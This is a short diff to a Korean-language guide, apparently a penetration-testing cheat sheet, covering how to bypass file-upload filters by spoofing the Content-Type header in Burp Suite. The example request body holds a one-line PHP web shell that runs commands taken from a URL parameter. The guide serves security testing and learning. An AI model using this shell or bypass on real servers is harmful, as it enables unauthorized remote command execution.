@@ -53,11 +53,11 @@ shell.pHp
 
 ### 3. MIME 타입 변조 (Burp Suite)
 
-Content-Type 헤더를 `image/jpeg` 또는 `image/png`로 변경하면 서버가 확장자로만 판단할 때 우회가 된다.
+Content-Type 헤더를 `image/jpeg`,`image/gif` 또는 `image/png`로 변경하면 서버가 확장자로만 판단할 때 우회가 된다.
 
 ```
-Content-Disposition: form-data; name="file"; filename="shell.php"
-Content-Type: image/jpeg
+Content-Disposition: form-data; name="<실제 파일 입력 필드명>"; filename="<업로드할 파일명>"
+Content-Type: <대상에서 허용하는 MIME 타입>
 
 <?php system($_GET['cmd']); ?>
 ```
